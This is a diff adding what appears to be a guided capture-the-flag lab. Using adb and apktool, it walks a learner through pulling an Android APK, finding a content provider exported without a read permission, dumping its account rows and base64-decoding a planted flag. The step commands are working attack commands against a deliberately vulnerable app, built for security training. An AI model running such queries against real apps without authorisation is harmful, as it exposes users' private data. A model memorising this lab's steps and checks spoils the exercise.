@@ -1,0 +1,36 @@
+briefing: >
+  A content provider is a database with a public address. If it is exported with
+  no read permission, every app on the device can query it. VaultBank exposes its
+  account ledger this way, and one row holds a secret stored encoded, not
+  encrypted. Query the provider and recover **your** value.
+steps:
+  - title: Pull the installed APK
+    body: >
+      Ask the package manager where VaultBank's APK lives, then pull it into your
+      workspace.
+    tool: terminal
+    cmd: 'adb pull "$(adb shell pm path org.masdojo.vaultbank | head -1 | cut -d: -f2)" vaultbank.apk'
+  - title: Find the exported provider
+    body: >
+      Decode the APK and read the `<provider>` entries. Note the
+      `android:authorities`, `android:exported`, and the absence of any
+      `readPermission`.
+    tool: terminal
+    cmd: apktool d -f -o vb vaultbank.apk && grep -n -A5 '<provider' vb/AndroidManifest.xml
+  - title: Query it as an outsider
+    body: >
+      The shell is just another caller. Build the URI from the authority plus a
+      path (the ledger lives under `/accounts`) and dump every row.
+    tool: terminal
+    cmd: adb shell content query --uri content://org.masdojo.vaultbank.provider/accounts
+    check: {type: terminal, output: 'content://|Row: '}
+  - title: Decode the odd row
+    body: >
+      One row's `account` value isn't an IBAN: it is a base64 blob. Decode it:
+      `echo '<value>' | base64 -d; echo`
+    tool: terminal
+    check: {type: terminal, answer: true}
+  - title: Submit the flag
+    body: >
+      Submit the decoded `FLAG{…}`. It is seeded for you.
+    check: {type: solved}
